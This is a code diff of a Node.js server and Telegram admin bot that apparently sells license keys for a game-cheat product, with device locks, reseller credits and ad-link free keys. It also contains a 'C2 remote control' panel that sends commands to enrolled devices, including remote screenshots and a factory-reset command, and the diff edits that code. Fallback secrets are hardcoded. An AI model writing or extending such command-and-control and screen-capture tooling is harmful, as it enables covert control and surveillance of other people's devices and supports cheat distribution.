@@ -21,11 +21,6 @@ const LINK_SECRET = process.env.LINK_SECRET || 'M1_FREE_KEY_SECRET_2026';
 const C2_SECRET = process.env.C2_SECRET || 'M1_C2_SECRET_2026_XYZ';
 const INTERNAL_API_SECRET = process.env.INTERNAL_API_SECRET || 'M1_INTERNAL_SHOP_SECRET_2026';
 
-// ═══════════════════════════════════════════════════
-//  LINK 2 TASK URL (VPLink se short hoga)
-// ═══════════════════════════════════════════════════
-// Yahan apne Link 2 task ka long URL daalo (Arolinks ka alag link ho ya koi bhi task page)
-// Example: "https://arolinks.com/task/xxxxx" (dusra task URL)
 const LINK2_TASK_URL = process.env.LINK2_TASK_URL || 'https://arolinks.com/';
 
 const COOLDOWN_MS = 12 * 60 * 60 * 1000;
@@ -126,9 +121,8 @@ function escapeHTML(text) {
 }
 
 // ============================================================
-// DEVICE LIMIT HELPERS (NEW)
+// DEVICE LIMIT HELPERS
 // ============================================================
-// deviceLimit string: '1', '2', '100', 'unlimited'
 function parseDeviceLimit(raw, isOwner) {
   if (!isOwner) return '1';
   const s = String(raw || '').trim().toLowerCase();
@@ -195,10 +189,10 @@ const keySchema = new mongoose.Schema({
   durationLabel: { type: String, default: null },
   createdBy: { type: Number, required: true },
   hwid: { type: String, default: null },
-  hwids: { type: [String], default: [] },       // NEW: multiple devices
+  hwids: { type: [String], default: [] },
   isPaused: { type: Boolean, default: false },
   pausedRemainingTime: { type: Number, default: 0 },
-  deviceLimit: { type: String, default: '1' }   // '1' | '2' | '100' | 'unlimited'
+  deviceLimit: { type: String, default: '1' }
 });
 
 const adminSchema = new mongoose.Schema({
@@ -438,7 +432,6 @@ app.post('/api/free-key/start2', async (req, res) => {
     const sep = CLAIM_PAGE_URL.includes('?') ? '&' : '?';
     const destinationUrl = `${CLAIM_PAGE_URL}${sep}sid=${encodeURIComponent(sessionId)}&tok=${encodeURIComponent(token)}`;
 
-    // VPLink se short karo
     const vpUrl = `https://vplink.in/api?api=${encodeURIComponent(VPLINK_API_TOKEN)}&url=${encodeURIComponent(destinationUrl)}&format=text`;
     let shortUrl = null;
     let vpError = null;
@@ -455,9 +448,6 @@ app.post('/api/free-key/start2', async (req, res) => {
     }
 
     if (!shortUrl) {
-      // VPLink fail — fallback: direct destination URL (task page) do
-      // Note: user ko direct claim page pe bhej dega, par task complete nahi hoga
-      // Better: LINK2_TASK_URL se redirect karo
       const fallbackUrl = `${LINK2_TASK_URL}${LINK2_TASK_URL.includes('?') ? '&' : '?'}sid=${encodeURIComponent(sessionId)}&tok=${encodeURIComponent(token)}`;
       await FreeSessionModel.create({
         sessionId, token, deviceHash, deviceInfo, status: 'pending', issuedKey: null,
@@ -477,7 +467,7 @@ app.post('/api/free-key/start2', async (req, res) => {
 });
 
 // ============================================================
-// CLAIM (dono links same endpoint)
+// CLAIM
 // ============================================================
 app.post('/api/free-key/claim', async (req, res) => {
   try {
@@ -523,7 +513,7 @@ app.post('/api/free-key/claim', async (req, res) => {
 });
 
 // ============================================================
-// VERIFY API — Multi-device support
+// VERIFY API
 // ============================================================
 app.post('/verify', async (req, res) => {
   const { key, hwid, panel, clientTime } = req.body;
@@ -549,11 +539,9 @@ app.post('/verify', async (req, res) => {
     const isUnlimited = maxDevices === Infinity;
 
     if (isUnlimited) {
-      // Unlimited — koi lock nahi
       if (keyData.hwid) { keyData.hwid = null; await keyData.save(); }
       if (keyData.hwids && keyData.hwids.length > 0) { keyData.hwids = []; await keyData.save(); }
     } else if (maxDevices === 1) {
-      // Single device
       if (!keyData.hwid) {
         keyData.hwid = hwid;
         keyData.hwids = [hwid];
@@ -562,7 +550,6 @@ app.post('/verify', async (req, res) => {
         return res.json({ success: false, message: "Device Mismatch!\nThis key is locked to another device.\nContact @m1cheatshopbot to reset.", serverTime: now });
       }
     } else {
-      // Multi-device limit (2, 3, 100, ...)
       if (!Array.isArray(keyData.hwids)) keyData.hwids = [];
       if (keyData.hwid && !keyData.hwids.includes(keyData.hwid)) keyData.hwids.push(keyData.hwid);
       if (!keyData.hwids.includes(hwid)) {
@@ -618,7 +605,7 @@ app.post('/api/key/status', async (req, res) => {
 });
 
 // ============================================================
-// C2 REMOTE CONTROL (UNCHANGED)
+// C2 REMOTE CONTROL
 // ============================================================
 const activeDevices = new Map();
 const pendingResults = new Map();
@@ -748,7 +735,7 @@ function c2RunCommand(deviceId, command, timeoutMs = 30000) {
 // ============================================================
 // INLINE MENU SYSTEM
 // ============================================================
-bot.onText(/\/menu|\/start/, (msg) => {
+bot.onText(/\/menu/, (msg) => {
   if (msg.from.id !== MAIN_OWNER_ID) return;
   bot.sendMessage(msg.chat.id, `👑 <b>M1 C2 ADMIN PANEL</b>\n\nSelect an option:`, {
     parse_mode: 'HTML',
@@ -903,6 +890,33 @@ bot.on('callback_query', async (query) => {
         requestedDeviceLimit, query
       });
     }
+    if (data.startsWith("gencustom:")) {
+      const reqId = data.slice('gencustom:'.length);
+      let pending = pendingGenDevice.get(reqId);
+      if (!pending) pending = pendingNewKey.get(reqId);
+      if (!pending) return bot.answerCallbackQuery(query.id, { text: "Request expire." });
+      if (pending.userId !== query.from.id && query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: "Sirf requester ke liye.", show_alert: true });
+      await bot.answerCallbackQuery(query.id, { text: "Custom number type karo" });
+      pendingCustomLimit.set(reqId, {
+        userId: query.from.id,
+        replyChatId: chatId,
+        durationMs: pending.durationMs,
+        durationLabel: pending.durationLabel,
+        panel: pending.panel,
+        customKey: pending.customKey || null
+      });
+      pendingGenDevice.delete(reqId);
+      pendingNewKey.delete(reqId);
+      return bot.sendMessage(chatId, "✏️ Device limit number type karo (1–10000):");
+    }
+    if (data.startsWith("gencancel:")) {
+      const reqId = data.slice('gencancel:'.length);
+      pendingGenDevice.delete(reqId);
+      pendingNewKey.delete(reqId);
+      pendingCustomLimit.delete(reqId);
+      await bot.answerCallbackQuery(query.id, { text: "Cancelled" });
+      return bot.editMessageText("❌ Key generation cancelled.", { chat_id: chatId, message_id: msgId });
+    }
     if (data.startsWith("bulkdev:")) {
       if (query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: "Sirf Owner.", show_alert: true });
       const parts = data.split(":");
@@ -1035,7 +1049,8 @@ bot.onText(/\/screenshot (\S+)/, async (msg, match) => {
   if (msg.from.id !== MAIN_OWNER_ID) return;
   try {
     await bot.sendMessage(msg.from.id, `📸 capturing ${match[1]}...`);
-    const b64 = await c2RunCommand(match[1], "screenshot", 60000);
+    const r = await c2RunCommand(match[1], "screenshot", 60000);
+    const b64 = r.output;
     if (b64 === 'ERROR') throw new Error('Screen capture failed');
     await bot.sendPhoto(msg.chat.id, Buffer.from(b64, 'base64'), { caption: `📸 Device: ${match[1]}` });
   } catch (e) { bot.sendMessage(msg.from.id, `❌ ${e.message}`); }
@@ -1079,20 +1094,20 @@ bot.onText(/\/factoryreset (\S+)$/, (msg, match) => {
 });
 
 // ============================================================
-// KEY GENERATION — Owner custom device limit flow
+// KEY GENERATION
 // ============================================================
 const pendingNewKey = new Map();
 const pendingBulkKey = new Map();
 const pendingGenDevice = new Map();
-const pendingCustomLimit = new Map(); // NEW: waiting for owner custom number input
+const pendingCustomLimit = new Map();
 
 async function issueSingleKeyWithCredits({ clickerId, replyChatId, durationMs, durationLabel, panel, customKey, requestedDeviceLimit, query }) {
   const isOwner = (clickerId === MAIN_OWNER_ID);
   const deviceLimit = parseDeviceLimit(requestedDeviceLimit, isOwner);
+  const reqCredits = calculateCredits(durationMs);
 
   if (!isOwner) {
     const adminData = await AdminModel.findOne({ userId: clickerId });
-    const reqCredits = calculateCredits(durationMs);
     if (!adminData || adminData.credits < reqCredits) {
       if (query) await bot.answerCallbackQuery(query.id, { text: "Insufficient credits!" });
       return bot.sendMessage(replyChatId, `❌ Need ${reqCredits} credits.`);
@@ -1100,7 +1115,6 @@ async function issueSingleKeyWithCredits({ clickerId, replyChatId, durationMs, d
     adminData.credits -= reqCredits;
     await adminData.save();
   }
-  const reqCredits = calculateCredits(durationMs);
   try {
     const created = await createKeyInDb({ durationMs, durationLabel, panel, createdBy: clickerId, customKey: customKey || null, deviceLimit });
     if (query) await bot.answerCallbackQuery(query.id, { text: "Key generated!" });
@@ -1118,7 +1132,6 @@ async function issueSingleKeyWithCredits({ clickerId, replyChatId, durationMs, d
   }
 }
 
-// ── Owner device limit chooser (with custom number button)
 async function askOwnerDeviceLimit(replyChatId, reqId, durationLabel, customKey) {
   const durationText = customKey ? `Custom: ${customKey} | ${durationLabel}` : durationLabel;
   await bot.sendMessage(replyChatId,
@@ -1264,18 +1277,17 @@ async function runBulkGeneration(query, pending, selectedPanel, deviceLimit) {
   }
 }
 
-// ═══════════════════════════════════════════════════
-//  CUSTOM DEVICE LIMIT TEXT INPUT (NEW)
-// ═══════════════════════════════════════════════════
+// ============================================================
+// CUSTOM DEVICE LIMIT TEXT INPUT
+// ============================================================
 bot.onText(/^(\d+)$/, async (msg, match) => {
   const chatId = msg.from.id;
   const text = match[1];
-  // Check if owner is waiting for custom limit
   let reqId = null;
   for (const [k, v] of pendingCustomLimit) {
     if (v.userId === chatId) { reqId = k; break; }
   }
-  if (!reqId) return; // Not waiting for custom limit, ignore
+  if (!reqId) return;
 
   const pending = pendingCustomLimit.get(reqId);
   pendingCustomLimit.delete(reqId);
@@ -1285,7 +1297,6 @@ bot.onText(/^(\d+)$/, async (msg, match) => {
     return bot.sendMessage(chatId, "❌ Invalid number. 1 se 10000 ke beech likho.");
   }
 
-  // Ab key generate karo
   const { durationMs, durationLabel, panel, customKey, replyChatId } = pending;
   await issueSingleKeyWithCredits({
     clickerId: chatId, replyChatId, durationMs, durationLabel,
@@ -1543,8 +1554,8 @@ bot.onText(/\/deloldkeys/, async (msg) => {
   if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "❌ Sirf Owner!");
   try {
     const currentTime = serverNow();
-    const result = await KeyModel.deleteMany({ $or: [{ expiry: { $lt: currentTime } }, { hwid: null, hwids: { $size: 0 } }] });
-    bot.sendMessage(chatId, `🧹 Removed ${result.deletedCount} old keys!`);
+    const result = await KeyModel.deleteMany({ expiry: { $lt: currentTime }, isPaused: false });
+    bot.sendMessage(chatId, `🧹 Removed ${result.deletedCount} expired keys!`);
   } catch (e) { bot.sendMessage(chatId, "⚠️ Error."); }
 });
 
@@ -1612,3 +1623,4 @@ process.on('unhandledRejection', (reason) => console.error('Unhandled Rejection:
 
 app.listen(PORT, '0.0.0.0', () => {
   console.log(`Server running on port ${PORT}`);
+});
